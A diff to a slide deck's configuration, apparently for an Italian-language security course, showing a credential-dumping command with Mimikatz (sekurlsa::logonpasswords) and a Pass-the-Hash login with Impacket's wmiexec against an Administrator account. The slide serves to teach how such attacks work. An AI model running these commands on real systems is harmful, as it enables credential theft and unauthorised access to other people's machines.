@@ -53,7 +53,7 @@ slides:
       # dump hash e ticket dalla memoria
       mimikatz # sekurlsa::logonpasswords
       # Pass-the-Hash con Impacket
-      wmiexec.py -hashes :NTHASH \
+      impacket-wmiexec -hashes :NTHASH \
         Administrator@198.51.100.50
     caption:
       it: "Mimikatz estrae hash e ticket da LSASS. Con l'hash ti autentichi via Impacket senza password."
